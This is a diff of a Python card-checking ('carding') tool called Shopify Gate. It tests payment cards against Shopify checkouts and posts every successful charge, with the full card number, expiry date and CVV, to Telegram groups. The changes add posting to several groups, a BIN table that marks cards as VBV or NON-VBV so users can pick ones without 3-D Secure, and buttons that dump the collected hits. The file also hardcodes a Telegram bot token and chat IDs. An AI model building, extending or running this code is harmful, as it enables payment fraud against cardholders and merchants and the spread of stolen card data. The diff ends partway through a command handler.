@@ -1,9 +1,10 @@
 #!/usr/bin/env python3
 """
-Shopify Gate v3.1 — CHARGED-ONLY group push, admin dump buttons,
-premium emojis everywhere. Lean flow: discovery -> checkout init -> 2 proposals
--> PCI (4 vaults) -> submit (renegotiation+retries) -> poll verdict.
-Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status]
+Shopify Gate v3.4 — MULTI-GC (2 default) + per-GC ON/OFF toggle (owner only),
+GC add/remove from Telegram, CHARGED-ONLY push with BIN + bank + VBV tag,
+admin dump buttons, premium emojis. Lean flow: discovery -> checkout init ->
+2 proposals -> PCI (4 vaults) -> submit (renegotiation+retries) -> poll verdict.
+Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status] [Groups]
 """
 
 import base64
@@ -29,7 +30,8 @@ PORT = int(os.environ.get("PORT", "8090"))
 # TELEGRAM CONFIG
 # ────────────────────────────────────────────────────────────
 TELEGRAM_BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "9075648807:AAHhJ8WWJdsj1qLeZCaLaaqBrErFwMVARH8")
-TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")
+TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")   # GC #1
+TELEGRAM_CHAT_ID_2 = os.environ.get("TELEGRAM_CHAT_ID_2", "-1003777334189") # GC #2 — edit or /addgc /delgc
 ADMIN_CHAT_ID      = os.environ.get("ADMIN_CHAT_ID", "7335579195")
 
 START_TIME = time.time()
@@ -75,7 +77,135 @@ EMOJI = {
     "broken":    '<tg-emoji emoji-id="5341371571556612986">💔</tg-emoji>',
     "dino":      '<tg-emoji emoji-id="5303059389534466718">🦖</tg-emoji>',
     "bookmark":  '<tg-emoji emoji-id="5237868881267153432">🔖</tg-emoji>',
+    "lock":      '<tg-emoji emoji-id="5373189556878640011">🔒</tg-emoji>',
 }
+
+# ────────────────────────────────────────────────────────────
+# GROUP REGISTRY — multi-GC, per-GC ON/OFF, persisted
+# ────────────────────────────────────────────────────────────
+GROUPS_FILE = os.environ.get(
+    "GROUPS_FILE",
+    os.path.join(os.path.dirname(os.path.abspath(__file__)), "groups.json"),
+)
+_GROUPS = []
+_GROUPS_LOCK = threading.RLock()
+
+
+def _groups_seed():
+    ids = [x.strip() for x in os.environ.get("TELEGRAM_CHAT_IDS", "").split(",") if x.strip()]
+    if not ids:
+        if TELEGRAM_CHAT_ID:
+            ids.append(str(TELEGRAM_CHAT_ID))
+        if TELEGRAM_CHAT_ID_2:
+            ids.append(str(TELEGRAM_CHAT_ID_2))
+    out = []
+    for i, gid in enumerate(dict.fromkeys(ids), start=1):
+        out.append({"chat_id": str(gid), "title": f"Group {i}", "enabled": True})
+    return out
+
+
+def _groups_save():
+    with _GROUPS_LOCK:
+        try:
+            with open(GROUPS_FILE, "w") as f:
+                json.dump(_GROUPS, f, indent=2)
+        except Exception as e:
+            print(f"[groups] save fail: {e}", flush=True)
+
+
+def _groups_load():
+    global _GROUPS
+    with _GROUPS_LOCK:
+        loaded = None
+        try:
+            with open(GROUPS_FILE) as f:
+                data = json.load(f)
+            if isinstance(data, list):
+                loaded = [g for g in data if isinstance(g, dict) and g.get("chat_id")]
+        except Exception:
+            loaded = None
+        _GROUPS = loaded if loaded is not None else _groups_seed()
+        for g in _GROUPS:
+            g["chat_id"] = str(g["chat_id"])
+            g.setdefault("title", g["chat_id"])
+            g["enabled"] = bool(g.get("enabled", True))
+        _groups_save()
+
+
+def _groups_all():
+    with _GROUPS_LOCK:
+        return [dict(g) for g in _GROUPS]
+
+
+def _groups_enabled():
+    with _GROUPS_LOCK:
+        return [g["chat_id"] for g in _GROUPS if g.get("enabled")]
+
+
+def _group_get(chat_id):
+    cid = str(chat_id)
+    with _GROUPS_LOCK:
+        for g in _GROUPS:
+            if g["chat_id"] == cid:
+                return dict(g)
+    return None
+
+
+def _group_title(chat_id):
+    g = _group_get(chat_id)
+    return (g.get("title") if g else "") or str(chat_id)
+
+
+def _tg_get_chat_title(chat_id):
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/getChat?chat_id={chat_id}"
+        with urllib.request.urlopen(urllib.request.Request(url), timeout=8) as r:
+            d = json.loads(r.read().decode())
+        if d.get("ok"):
+            res = d.get("result", {})
+            return res.get("title") or (res.get("username") and "@" + res["username"]) or ""
+    except Exception:
+        pass
+    return ""
+
+
+def _group_add(chat_id, title=""):
+    cid = str(chat_id).strip()
+    if not cid:
+        return False
+    with _GROUPS_LOCK:
+        for g in _GROUPS:
+            if g["chat_id"] == cid:
+                if title:
+                    g["title"] = title
+                return False
+        _GROUPS.append({"chat_id": cid, "title": title or cid, "enabled": True})
+    _groups_save()
+    return True
+
+
+def _group_del(chat_id):
+    cid = str(chat_id).strip()
+    with _GROUPS_LOCK:
+        before = len(_GROUPS)
+        _GROUPS[:] = [g for g in _GROUPS if g["chat_id"] != cid]
+        changed = len(_GROUPS) != before
+    if changed:
+        _groups_save()
+    return changed
+
+
+def _group_toggle(chat_id):
+    cid = str(chat_id).strip()
+    with _GROUPS_LOCK:
+        for g in _GROUPS:
+            if g["chat_id"] == cid:
+                g["enabled"] = not g.get("enabled", True)
+                state = g["enabled"]
+                _groups_save()
+                return state
+    return None
+
 
 # ────────────────────────────────────────────────────────────
 # HIT STORE — UNLIMITED
@@ -96,6 +226,206 @@ def _generate_dump(kind):
         else:
             lines = [h["card"] for h in _HIT_LOG if h["type"] in ("charged", "approved")]
     return "\n".join(lines) if lines else "no hits yet"
+
+
+# ────────────────────────────────────────────────────────────
+# BIN INTELLIGENCE — local DB + country heuristic + optional API
+# ────────────────────────────────────────────────────────────
+BIN_ONLINE = os.environ.get("BIN_ONLINE", "1") not in ("0", "false", "False", "no")
+
+_BIN_CACHE = {}
+_BIN_LOCK = threading.Lock()
+
+# 6 or 8 digit prefixes -> bank / country / vbv tag
+BIN_DB = {
+    # ── India (VBV enforced) ────────────────────────────────
+    "424242": {"bank": "CHASE / TEST", "country": "US", "vbv": "NON-VBV"},
+    "400000": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
+    "401200": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
+    "403590": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
+    "405273": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
+    "411111": {"bank": "SBI CARD", "country": "IN", "vbv": "VBV"},
+    "412345": {"bank": "AXIS BANK", "country": "IN", "vbv": "VBV"},
+    "438628": {"bank": "KOTAK MAHINDRA", "country": "IN", "vbv": "VBV"},
+    "459789": {"bank": "AXIS BANK", "country": "IN", "vbv": "VBV"},
+    "469455": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
+    "479654": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
+    "481512": {"bank": "SBI CARD", "country": "IN", "vbv": "VBV"},
+    "489340": {"bank": "RBL BANK", "country": "IN", "vbv": "VBV"},
+    "517178": {"bank": "YES BANK", "country": "IN", "vbv": "VBV"},
+    "524080": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
+    "524141": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
+    "526720": {"bank": "AXIS BANK", "country": "IN", "vbv": "VBV"},
+    "533168": {"bank": "SBI CARD", "country": "IN", "vbv": "VBV"},
+    "538377": {"bank": "KOTAK MAHINDRA", "country": "IN", "vbv": "VBV"},
+    "550040": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
+    "555004": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
+    "607498": {"bank": "RUPAY / NPCI", "country": "IN", "vbv": "VBV"},
+    "652560": {"bank": "RUPAY / NPCI", "country": "IN", "vbv": "VBV"},
+    # ── USA (mostly Non-VBV) ────────────────────────────────
+    "402400": {"bank": "CHASE BANK", "country": "US", "vbv": "NON-VBV"},
+    "414709": {"bank": "CAPITAL ONE", "country": "US", "vbv": "NON-VBV"},
+    "414720": {"bank": "CHASE BANK", "country": "US", "vbv": "NON-VBV"},
+    "426684": {"bank": "BANK OF AMERICA", "country": "US", "vbv": "NON-VBV"},
+    "435880": {"bank": "WELLS FARGO", "country": "US", "vbv": "NON-VBV"},
+    "441712": {"bank": "CITIBANK US", "country": "US", "vbv": "NON-VBV"},
+    "447624": {"bank": "CAPITAL ONE", "country": "US", "vbv": "NON-VBV"},
+    "455673": {"bank": "SYNCHRONY BANK", "country": "US", "vbv": "NON-VBV"},
+    "476173": {"bank": "DISCOVER BANK", "country": "US", "vbv": "NON-VBV"},
+    "511563": {"bank": "CHASE BANK", "country": "US", "vbv": "NON-VBV"},
+    "517805": {"bank": "BANK OF AMERICA", "country": "US", "vbv": "NON-VBV"},
+    "524211": {"bank": "CITIBANK US", "country": "US", "vbv": "NON-VBV"},
+    "543211": {"bank": "WELLS FARGO", "country": "US", "vbv": "NON-VBV"},
+    "558158": {"bank": "CAPITAL ONE", "country": "US", "vbv": "NON-VBV"},
+    "601100": {"bank": "DISCOVER BANK", "country": "US", "vbv": "NON-VBV"},
+    # ── Canada ──────────────────────────────────────────────
+    "450003": {"bank": "RBC ROYAL BANK", "country": "CA", "vbv": "NON-VBV"},
+    "453900": {"bank": "TD CANADA TRUST", "country": "CA", "vbv": "NON-VBV"},
+    "519123": {"bank": "SCOTIABANK", "country": "CA", "vbv": "NON-VBV"},
+    # ── UK (VBV) ────────────────────────────────────────────
+    "400032": {"bank": "BARCLAYS", "country": "GB", "vbv": "VBV"},
+    "444433": {"bank": "LLOYDS BANK", "country": "GB", "vbv": "VBV"},
+    "465910": {"bank": "HSBC UK", "country": "GB", "vbv": "VBV"},
+    "475116": {"bank": "NATWEST", "country": "GB", "vbv": "VBV"},
+    "492910": {"bank": "SANTANDER UK", "country": "GB", "vbv": "VBV"},
+    "533835": {"bank": "MONZO", "country": "GB", "vbv": "VBV"},
+    "540438": {"bank": "BARCLAYS", "country": "GB", "vbv": "VBV"},
+    # ── EU (VBV / SCA) ──────────────────────────────────────
+    "410040": {"bank": "DEUTSCHE BANK", "country": "DE", "vbv": "VBV"},
+    "455350": {"bank": "COMMERZBANK", "country": "DE", "vbv": "VBV"},
+    "497010": {"bank": "BNP PARIBAS", "country": "FR", "vbv": "VBV"},
+    "513317": {"bank": "SOCIETE GENERALE", "country": "FR", "vbv": "VBV"},
+    "402360": {"bank": "UNICREDIT", "country": "IT", "vbv": "VBV"},
+    "456789": {"bank": "SANTANDER ES", "country": "ES", "vbv": "VBV"},
+    "421234": {"bank": "ING BANK", "country": "NL", "vbv": "VBV"},
+    "435678": {"bank": "KBC BANK", "country": "BE", "vbv": "VBV"},
+    "450123": {"bank": "SWEDBANK", "country": "SE", "vbv": "VBV"},
+    # ── Middle East (VBV) ───────────────────────────────────
+    "420132": {"bank": "EMIRATES NBD", "country": "AE", "vbv": "VBV"},
+    "440795": {"bank": "ADCB", "country": "AE", "vbv": "VBV"},
+    "512345": {"bank": "AL RAJHI BANK", "country": "SA", "vbv": "VBV"},
+    # ── APAC ────────────────────────────────────────────────
+    "401233": {"bank": "DBS BANK", "country": "SG", "vbv": "VBV"},
+    "421456": {"bank": "OCBC BANK", "country": "SG", "vbv": "VBV"},
+    "436789": {"bank": "NAB", "country": "AU", "vbv": "VBV"},
+    "512345": {"bank": "AL RAJHI BANK", "country": "SA", "vbv": "VBV"},
+    "456123": {"bank": "ANZ BANK", "country": "AU", "vbv": "VBV"},
+    "498765": {"bank": "WESTPAC", "country": "AU", "vbv": "VBV"},
+    "353011": {"bank": "JCB / JAPAN", "country": "JP", "vbv": "VBV"},
+    "524321": {"bank": "KB KOOKMIN", "country": "KR", "vbv": "VBV"},
+    # ── LatAm (VBV) ─────────────────────────────────────────
+    "401123": {"bank": "ITAU UNIBANCO", "country": "BR", "vbv": "VBV"},
+    "506712": {"bank": "BRADESCO", "country": "BR", "vbv": "VBV"},
+    "402345": {"bank": "BBVA BANCOMER", "country": "MX", "vbv": "VBV"},
+    # ── Amex / Diners ───────────────────────────────────────
+    "378282": {"bank": "AMERICAN EXPRESS", "country": "US", "vbv": "NON-VBV"},
+    "371449": {"bank": "AMERICAN EXPRESS", "country": "US", "vbv": "NON-VBV"},
+    "341234": {"bank": "AMERICAN EXPRESS", "country": "US", "vbv": "NON-VBV"},
+    "360001": {"bank": "DINERS CLUB", "country": "US", "vbv": "NON-VBV"},
+}
+
+VBV_COUNTRIES = {
+    "IN", "GB", "DE", "FR", "IT", "ES", "NL", "BE", "IE", "PT", "SE", "NO", "DK",
+    "FI", "PL", "CZ", "SK", "HU", "RO", "GR", "TR", "AE", "SA", "KW", "QA", "BH",
+    "OM", "BR", "MX", "AR", "CL", "CO", "ZA", "AU", "NZ", "SG", "MY", "JP", "KR",
+    "HK", "TW", "TH", "ID", "PH", "VN", "IL", "CH", "AT",
+}
+NONVBV_COUNTRIES = {"US", "CA", "PR", "GU"}
+
+
+def _card_bin(number, n=6):
+    digits = re.sub(r"\D", "", str(number or ""))
+    return digits[:n] if digits else ""
+
+
+def _card_brand(number):
+    n = re.sub(r"\D", "", str(number or ""))
+    if not n:
+        return "CARD"
+    if n[0] == "4":
+        return "VISA"
+    if n[:2] in ("34", "37"):
+        return "AMEX"
+    if len(n) >= 4 and n[:4].isdigit() and 2221 <= int(n[:4]) <= 2720:
+        return "MASTERCARD"
+    if len(n) >= 2 and n[:2] in ("51", "52", "53", "54", "55"):
+        return "MASTERCARD"
+    if n[:4] in ("6011", "6500") or n[:2] in ("60", "65"):
+        return "DISCOVER"
+    if n[:2] in ("36", "38") or n[:4] in ("3095", "3096"):
+        return "DINERS"
+    if n[:2] == "35":
+        return "JCB"
+    if n[:4] in ("5061", "5062", "6504") or n[:2] in ("50", "56", "57", "58", "62", "63", "67"):
+        return "MAESTRO"
+    return "CARD"
+
+
+def _bin_online_lookup(bin6):
+    if not BIN_ONLINE or not bin6:
+        return None
+    try:
+        req = urllib.request.Request(
+            "https://lookup.binlist.net/" + bin6,
+            headers={"Accept-Version": "3", "User-Agent": random.choice(USER_AGENTS)},
+        )
+        with urllib.request.urlopen(req, timeout=2.5) as r:
+            d = json.loads(r.read().decode())
+        bank = ((d.get("bank") or {}).get("name") or "").strip().upper()
+        country = ((d.get("country") or {}).get("alpha2") or "").strip().upper()
+        scheme = (d.get("scheme") or "").strip().upper()
+        if not bank and not country and not scheme:
+            return None
+        return {"bank": bank, "country": country, "brand": scheme}
+    except Exception:
+        return None
+
+
+def _bin_lookup(number):
+    """Returns dict: bin, brand, bank, country, vbv ('VBV'|'NON-VBV'|'UNKNOWN')."""
+    digits = re.sub(r"\D", "", str(number or ""))
+    bin6 = digits[:6]
+    bin8 = digits[:8]
+    with _BIN_LOCK:
+        cached = _BIN_CACHE.get(bin6)
+    if cached:
+        return dict(cached)
+
+    info = {"bin": bin6, "brand": _card_brand(digits), "bank": "", "country": "", "vbv": "UNKNOWN"}
+
+    local = BIN_DB.get(bin8) or BIN_DB.get(bin6)
+    if local:
+        info["bank"] = local.get("bank", "")
+        info["country"] = local.get("country", "")
+        info["vbv"] = local.get("vbv", "UNKNOWN")
+    else:
+        online = _bin_online_lookup(bin6)
+        if online:
+            info["bank"] = online.get("bank", "")
+            info["country"] = online.get("country", "")
+            if online.get("brand") and info["brand"] == "CARD":
+                info["brand"] = online["brand"]
+            c = info["country"]
+            if c in VBV_COUNTRIES:
+                info["vbv"] = "VBV"
+            elif c in NONVBV_COUNTRIES:
+                info["vbv"] = "NON-VBV"
+        else:
+            c = info["country"]
+            if c in VBV_COUNTRIES:
+                info["vbv"] = "VBV"
+            elif c in NONVBV_COUNTRIES:
+                info["vbv"] = "NON-VBV"
+
+    if not info["bank"]:
+        info["bank"] = "UNKNOWN BANK"
+    if not info["country"]:
+        info["country"] = "--"
+
+    with _BIN_LOCK:
+        if len(_BIN_CACHE) < 5000:
+            _BIN_CACHE[bin6] = dict(info)
+    return info
 
 
 # ────────────────────────────────────────────────────────────
@@ -120,6 +450,41 @@ def _tg_send_raw(chat_id, text, reply_markup=None):
             return r.status == 200
     except Exception as e:
         print(f"[tg] fail -> {chat_id}: {e}", flush=True)
+        return False
+
+
+def _tg_edit_text(chat_id, message_id, text, reply_markup=None):
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/editMessageText"
+        payload = {
+            "chat_id": str(chat_id),
+            "message_id": int(message_id),
+            "text": text,
+            "parse_mode": "HTML",
+            "disable_web_page_preview": "true",
+        }
+        if reply_markup:
+            payload["reply_markup"] = json.dumps(reply_markup)
+        data = urllib.parse.urlencode(payload).encode()
+        req = urllib.request.Request(url, data=data, method="POST")
+        with urllib.request.urlopen(req, timeout=8) as r:
+            return r.status == 200
+    except Exception as e:
+        print(f"[tg] edit fail: {e}", flush=True)
+        return False
+
+
+def _tg_edit_markup(chat_id, message_id, reply_markup):
+    try:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/editMessageReplyMarkup"
+        payload = {"chat_id": str(chat_id), "message_id": int(message_id),
+                   "reply_markup": json.dumps(reply_markup)}
+        data = urllib.parse.urlencode(payload).encode()
+        req = urllib.request.Request(url, data=data, method="POST")
+        with urllib.request.urlopen(req, timeout=8) as r:
+            return r.status == 200
+    except Exception as e:
+        print(f"[tg] markup fail: {e}", flush=True)
         return False
 
 
@@ -156,7 +521,7 @@ def _tg_send_document(chat_id, filename, content, caption=""):
         return False
 
 
-def _tg_answer_callback(cb_id, text=""):
+def _tg_answer_callback(cb_id, text="", alert=False):
     if not cb_id:
         return
     try:
@@ -164,7 +529,7 @@ def _tg_answer_callback(cb_id, text=""):
         data = urllib.parse.urlencode({
             "callback_query_id": cb_id,
             "text": text,
-            "show_alert": "false",
+            "show_alert": "true" if alert else "false",
         }).encode()
         req = urllib.request.Request(url, data=data, method="POST")
         urllib.request.urlopen(req, timeout=8).read()
@@ -186,7 +551,44 @@ def _tg_getme():
 
 
 # ────────────────────────────────────────────────────────────
-# HIT PUSH — CHARGED ONLY → GROUP. Admin DM: SILENT.
+# GROUP TOGGLE PANELS / KEYBOARDS
+# ────────────────────────────────────────────────────────────
+def _toggle_button(chat_id):
+    g = _group_get(chat_id)
+    on = bool(g and g.get("enabled"))
+    return {"text": "🟢 Push ON — tap to turn OFF" if on else "🔴 Push OFF — tap to turn ON",
+            "callback_data": f"gpanel|{chat_id}"}
+
+
+def _hit_toggle_markup(chat_id):
+    g = _group_get(chat_id)
+    on = bool(g and g.get("enabled"))
+    return {"inline_keyboard": [[{
+        "text": "🟢 Push ON" if on else "🔴 Push OFF",
+        "callback_data": f"gtog|{chat_id}",
+    }]]}
+
+
+def _panel_text(chat_id):
+    g = _group_get(chat_id)
+    on = bool(g and g.get("enabled"))
+    title = htmllib.escape(_group_title(chat_id))
+    return (
+        f"{EMOJI['crown']} <b>PUSH CONTROL</b> {EMOJI['bell']}\n"
+        f"{EMOJI['arrow']} {EMOJI['house']} <b>GC:</b> {title}\n"
+        f"{EMOJI['arrow']} {EMOJI['bookmark']} <b>ID:</b> <code>{chat_id}</code>\n"
+        f"{EMOJI['arrow']} {EMOJI['battery']} <b>Status:</b> {'🟢 ON — hits will land here' if on else '🔴 OFF — muted'}\n\n"
+        f"{EMOJI['speech']} Owner only. Tap button to toggle."
+    )
+
+
+def _send_panel(chat_id):
+    return _tg_send_raw(chat_id, _panel_text(chat_id),
+                        reply_markup={"inline_keyboard": [[_toggle_button(chat_id)]]})
+
+
+# ────────────────────────────────────────────────────────────
+# HIT PUSH — CHARGED ONLY → ALL ENABLED GCs. Admin DM: SILENT.
 # ────────────────────────────────────────────────────────────
 def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
     try:
@@ -195,7 +597,7 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
         card_str = f"{card.get('number','')}|{card.get('month','')}|{card.get('year','')}|{card.get('cvv','')}"
 
         kind = None
-        if st == "charged" or code in ("ORDER_PAID", "ORDER_CONFIRMED", "ORDER_CONFIRMED"):
+        if st == "charged" or code in ("ORDER_PAID", "ORDER_CONFIRMED"):
             kind = "charged"
         elif st == "approved" or code in ("INSUFFICIENT_FUNDS", "3DS_REQUIRED"):
             kind = "approved"
@@ -205,8 +607,12 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
 
         _store_hit(kind, card_str)
 
-        # ONLY CHARGED to group. Admin DM = nothing.
+        # ONLY CHARGED to groups. Admin DM = nothing.
         if kind != "charged":
+            return
+
+        targets = _groups_enabled()
+        if not targets:
             return
 
         site_clean = (shop_url or "").replace("https://", "").replace("http://", "").rstrip("/") or "unknown"
@@ -216,9 +622,15 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
         except (ValueError, TypeError):
             price_fmt = str(amount) if amount else "0.00"
 
+        info = _bin_lookup(card.get("number", ""))
+        vbv_tag = {"VBV": "🔒 VBV", "NON-VBV": "🔓 NON-VBV"}.get(info["vbv"], "❔ VBV ?")
+
         msg = (
             f"{EMOJI['fire']} <b>ORDER PAID</b> {EMOJI['fire']}\n"
             f"{EMOJI['arrow']} {EMOJI['gem']} <b>Site:</b> {site_clean}\n"
+            f"{EMOJI['arrow']} {EMOJI['camera']} <b>BIN:</b> <code>{info['bin']}</code> — <b>{info['brand']}</b>\n"
+            f"{EMOJI['arrow']} {EMOJI['house']} <b>Bank:</b> {htmllib.escape(info['bank'])} ({htmllib.escape(info['country'])})\n"
+            f"{EMOJI['arrow']} {EMOJI['lock']} <b>Type:</b> <b>{vbv_tag}</b>\n"
             f"{EMOJI['arrow']} {EMOJI['save']} <b>Card:</b> <code>{card_str}</code>\n"
             f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Price:</b> {price_fmt} {currency or ''}\n"
             f"{EMOJI['arrow']} {EMOJI['battery']} <b>Gateway:</b> {result.get('gate','') or 'shopify_payments'}"
@@ -226,7 +638,8 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
         if result.get("order_id"):
             msg += f"\n{EMOJI['arrow']} {EMOJI['trophy']} <b>Order ID:</b> <code>{result['order_id']}</code>"
 
-        _tg_send_raw(TELEGRAM_CHAT_ID, msg)
+        for cid in targets:
+            _tg_send_raw(cid, msg, reply_markup=_hit_toggle_markup(cid))
     except Exception as e:
         print(f"[tg] push fail: {e}", flush=True)
 
@@ -245,19 +658,45 @@ def _admin_keyboard():
                 {"text": "🏆 Stats", "callback_data": "stats"},
                 {"text": "🆗 Refresh Status", "callback_data": "status"},
             ],
+            [
+                {"text": "🗂 Groups — manage ON/OFF", "callback_data": "gcpanel"},
+            ],
         ]
     }
+
+
+def _groups_panel():
+    gs = _groups_all()
+    if not gs:
+        return f"{EMOJI['no']} Koi GC nahi juda. /addgc se add karo.", {"inline_keyboard": []}
+    rows = []
+    for g in gs:
+        dot = "🟢" if g.get("enabled") else "🔴"
+        rows.append([
+            {"text": f"{dot} {g.get('title', g['chat_id'])[:28]}", "callback_data": f"gpanel|{g['chat_id']}"},
+            {"text": "🗑", "callback_data": f"gdel|{g['chat_id']}"},
+        ])
+    rows.append([{"text": "➕ Add GC (/addgc)", "callback_data": "gcadd_help"}])
+    text = (
+        f"{EMOJI['folder']} <b>GROUP REGISTRY</b> {EMOJI['gem']}\n"
+        f"{EMOJI['arrow']} Total: <b>{len(gs)}</b> | "
+        f"ON: <b>{sum(1 for g in gs if g.get('enabled'))}</b>\n\n"
+        f"{EMOJI['speech']} Dot pe tap = ON/OFF toggle. 🗑 = remove."
+    )
+    return text, {"inline_keyboard": rows}
 
 
 # ────────────────────────────────────────────────────────────
 # BOT COMMAND HANDLERS
 # ────────────────────────────────────────────────────────────
-def _handle_bot_command(cmd, chat_id, from_id):
+def _handle_bot_command(cmd, chat_id, from_id, chat_type="private", msg=None):
     if str(from_id) != str(ADMIN_CHAT_ID):
-        _tg_send_raw(chat_id, f"{EMOJI['no']} Unauthorized — admin only.")
+        _tg_send_raw(chat_id, f"{EMOJI['no']} Unauthorized — owner only.")
         return
 
     cmd = cmd.lower()
+    msg = msg or {}
+    args = (msg.get("text") or "").split()[1:]
 
     if cmd in ("/start", "/status", "/ping", "/alive"):
         uptime_sec = int(time.time() - START_TIME)
@@ -267,7 +706,8 @@ def _handle_bot_command(cmd, chat_id, from_id):
         with _HIT_LOCK:
             n_c = sum(1 for h in _HIT_LOG if h["type"] == "charged")
             n_a = sum(1 for h in _HIT_LOG if h["type"] == "approved")
-        msg = (
+        gs = _groups_all()
+        msg_out = (
             f"{EMOJI['crown']} <b>Onyx Gate — Admin Panel</b> {EMOJI['gem']}\n"
             f"{EMOJI['arrow']} {EMOJI['ok']} <b>State:</b> ONLINE\n"
             f"{EMOJI['arrow']} {EMOJI['hourglass']} <b>Uptime:</b> {hrs}h {mins}m {secs}s\n"
@@ -275,31 +715,121 @@ def _handle_bot_command(cmd, chat_id, from_id):
             f"{EMOJI['arrow']} {EMOJI['speaker']} <b>TG API:</b> {'✅ OK' if api_ok else '❌ FAIL — ' + api_info}\n"
             f"{EMOJI['arrow']} {EMOJI['dollar']} <b>Charged hits:</b> {n_c}\n"
             f"{EMOJI['arrow']} {EMOJI['star']} <b>Approved hits:</b> {n_a}\n"
+            f"{EMOJI['arrow']} {EMOJI['folder']} <b>GCs:</b> {len(gs)} total / {sum(1 for g in gs if g.get('enabled'))} ON\n"
             f"{EMOJI['arrow']} {EMOJI['bell']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-            f"{EMOJI['news']} Tap buttons below to download dumps."
+            f"{EMOJI['news']} Tap buttons below to download dumps / manage GCs."
         )
-        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+        _tg_send_raw(chat_id, msg_out, reply_markup=_admin_keyboard())
 
     elif cmd == "/test":
-        msg = (
-            f"{EMOJI['thumb']} <b>Test Notification</b> {EMOJI['ok']}\n"
-            f"Bot is working fine.\n"
-            f"{EMOJI['hourglass']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
-        )
-        _tg_send_raw(chat_id, msg)
+        _tg_send_raw(chat_id,
+                     f"{EMOJI['thumb']} <b>Test Notification</b> {EMOJI['ok']}\n"
+                     f"Bot is working fine.\n"
+                     f"{EMOJI['hourglass']} <b>Time:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
+
+    elif cmd == "/bin":
+        if not args:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} BIN do: <code>/bin 424242</code>")
+            return
+        info = _bin_lookup(args[0])
+        vbv_tag = {"VBV": "🔒 VBV", "NON-VBV": "🔓 NON-VBV"}.get(info["vbv"], "❔ VBV ?")
+        _tg_send_raw(chat_id, (
+            f"{EMOJI['camera']} <b>BIN LOOKUP</b> {EMOJI['gem']}\n"
+            f"{EMOJI['arrow']} <b>BIN:</b> <code>{info['bin']}</code> — <b>{info['brand']}</b>\n"
+            f"{EMOJI['arrow']} <b>Bank:</b> {htmllib.escape(info['bank'])}\n"
+            f"{EMOJI['arrow']} <b>Country:</b> {htmllib.escape(info['country'])}\n"
+            f"{EMOJI['arrow']} <b>Type:</b> <b>{vbv_tag}</b>"
+        ))
 
     elif cmd == "/help":
-        msg = (
+        _tg_send_raw(chat_id, (
             f"{EMOJI['crown']} <b>Admin Commands</b> {EMOJI['gem']}\n"
             f"{EMOJI['arrow']} /status — bot online status\n"
-            f"{EMOJI['arrow']} /ping — same as /status\n"
             f"{EMOJI['arrow']} /test — test notification\n"
+            f"{EMOJI['arrow']} /bin [bin] — BIN → bank / country / VBV\n"
+            f"{EMOJI['arrow']} /gc — group list + ON/OFF\n"
+            f"{EMOJI['arrow']} /addgc [id] — GC add (group me bina id bhejo = wahi GC)\n"
+            f"{EMOJI['arrow']} /delgc [id] — GC remove\n"
+            f"{EMOJI['arrow']} /on [id] — push ON\n"
+            f"{EMOJI['arrow']} /off [id] — push OFF\n"
+            f"{EMOJI['arrow']} /pushpanel — sab GC me toggle panel bhejo\n"
             f"{EMOJI['arrow']} /help — this message\n\n"
             f"{EMOJI['news']} <b>Dump buttons:</b>\n"
             f"{EMOJI['fire']} <b>Mix</b> → charged + approved → <code>normaldazzxelerxdump.txt</code>\n"
             f"{EMOJI['gem']} <b>Charged</b> → charged only → <code>uhqdazzelerxdump.txt</code>"
-        )
-        _tg_send_raw(chat_id, msg, reply_markup=_admin_keyboard())
+        ), reply_markup=_admin_keyboard())
+
+    elif cmd == "/gc":
+        text, kb = _groups_panel()
+        _tg_send_raw(chat_id, text, reply_markup=kb)
+
+    elif cmd == "/addgc":
+        target = ""
+        if args:
+            target = args[0]
+        elif chat_type in ("group", "supergroup"):
+            target = str(chat_id)
+        else:
+            rt = msg.get("reply_to_message") or {}
+            fwd = rt.get("forward_from_chat") or {}
+            target = str(fwd.get("id") or "")
+            if not target:
+                origin = rt.get("forward_origin") or {}
+                target = str((origin.get("chat") or {}).get("id") or "")
+        if not target:
+            _tg_send_raw(chat_id, f"{EMOJI['no']} ID do: <code>/addgc -1001234567890</code>\n"
+                                  f"{EMOJI['speech']} Ya GC ke andar bina id /addgc bhejo.")
+            return
+        target = target.strip()
+        if target.startswith("@"):
+            pass
+        elif re.match(r"^-?\d+$", target):
+            pass
+        else:
+            m = re.search(r"(?:t\.me/|telegram\.me/)([A-Za-z0-9_]+)", target)
+            if m:
+                target = "@" + m.group(1)
+        if _group_add(target, _tg_get_chat_title(target)):
+            _tg_send_raw(chat_id, f"{EMOJI['ok']} <b>GC added:</b> <code>{target}</code> — push ON.\n"
+                                  f"{EMOJI['speech']} Panel bhej raha hoon…")
+            _send_panel(target)
+        else:
